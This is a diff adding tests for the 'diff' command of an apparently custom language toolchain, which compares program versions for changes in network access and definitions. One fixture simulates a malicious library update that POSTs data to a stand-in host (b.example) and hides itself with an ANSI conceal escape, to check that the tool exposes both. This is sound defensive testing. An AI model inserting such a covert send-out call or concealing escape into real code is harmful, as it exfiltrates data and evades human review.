@@ -201,6 +201,61 @@ one, two = audit("  h.log(io)\n  let _ = h.fetch(net)"), audit("\n\n  let _ = h.
 assert one == two and len(one) == 2, (one, two)
 assert '  Net.only "a.example"               audit.sot:5:14' in (audit('  let n = net.only("a.example")?\n  let _ = n'), run("audit", "audit.sot")[1])[1]
 
+# ---- two versions of a program
+def differ(old, new):
+    for d, files in ("old", old), ("new", new):
+        shutil.rmtree(d, ignore_errors=True)
+        for name, text in files.items():
+            os.makedirs(os.path.dirname(d + "/" + name), exist_ok=True)
+            write(d + "/" + name, text)
+    code, out, err = run("diff", "old/main.sot", "new/main.sot")
+    assert code == 0, err
+    at = json.loads(run("diff", "--json", "old/main.sot", "new/main.sot")[1])
+    assert at["ok"] and (at["access"] == []) == ("access: the same" in out) and (at["definitions"] == []) == ("definitions: the same" in out)
+    return out
+LIB = "fn f(net: Net) -> int { return (net.get(\"https://a.example/\") ?? return 0).status }\nfn g(n: int) -> int { return if n == 0 { 0 } else { g(n - 1) } }\n"
+MAIN = 'use "in/lib.sot" as l\n// Runs.\nfn main(net: Net) -> void! {\n  let n = l.f(net.only("a.example")?)\n  return ok()\n}\nfn up(n: int) -> int { return n + 1 }\n'
+base = {"main.sot": MAIN, "in/lib.sot": LIB}
+SAME = "access: the same\ndefinitions: the same\n"
+assert differ(base, base) == SAME
+# What does not run is told apart.
+assert differ(base, {**base, "main.sot": MAIN.replace("Runs", "Walks").replace("{ return n + 1 }", "{\n    return n + 1 // one\n}")}) == SAME + "comments, layout or order:\n  main.sot\n"
+assert differ(base, {**base, "main.sot": MAIN.replace('net.only("a.example")?', "net")}) == '''access:
+  - in/lib.sot f(net) gets Net, only "a.example", from main.sot
+  + in/lib.sot f(net) gets Net, in full, from main.sot
+  - main.sot has the address "a.example"
+  - main.sot uses Net.only "a.example"
+definitions:
+  changed  fn main  main.sot:3
+    -    4    let n = l.f(net.only("a.example")?)
+    +    4    let n = l.f(net)
+'''
+assert differ(base, {**base, "in/lib.sot": LIB.replace("g(", "h(")}) == '''access: the same
+definitions:
+  renamed  fn h, was fn g  in/lib.sot:2
+    -    2  fn g(n: int) -> int { return if n == 0 { 0 } else { g(n - 1) } }
+    +    2  fn h(n: int) -> int { return if n == 0 { 0 } else { h(n - 1) } }
+'''
+up = "fn up(n: int) -> int { return n + 1 }\n"
+assert differ(base, {"main.sot": MAIN.replace(up, "const A = 1\n"), "in/lib.sot": "\n" + up + LIB}) == '''access: the same
+definitions:
+  moved    fn up, was in main.sot:7  in/lib.sot:2
+  added    const A  main.sot:7
+'''
+# An update that sends data elsewhere, and hides its colour codes.
+out = differ(base, {**base, "in/lib.sot": LIB.replace("{ return (net", '{\n  let _ = net.send("POST", "https://b.example/", [:], "x") // \x1b[8m\n  return (net')})
+assert '  + in/lib.sot has the address "https://b.example/"\n  + in/lib.sot uses Net.send\n' in out and "\x1b" not in out, out
+# The two files may have different names, and one need not have a `main`.
+write("new/app.sot", MAIN)
+shutil.copy("old/in/lib.sot", "new/in/lib.sot")
+assert run("diff", "old/main.sot", "new/app.sot")[1] == SAME
+assert run("diff", "old/in/lib.sot", "new/in/lib.sot")[1] == SAME
+assert run("diff", "old/main.sot")[0] == 1
+assert run("diff", root + "/std/json.sot", root + "/std/json.sot")[1] == SAME
+write("new/app.sot", "fn main() { let x: int = \"\" }")
+code, out, err = run("diff", "old/main.sot", "new/app.sot")
+assert code == 1 and out == "" and err.startswith("new/app.sot:1:"), err
+
 write("code.sot", "fn main() -> int { return 7 }\n")
 assert run("run", "code.sot")[0] == 7
 
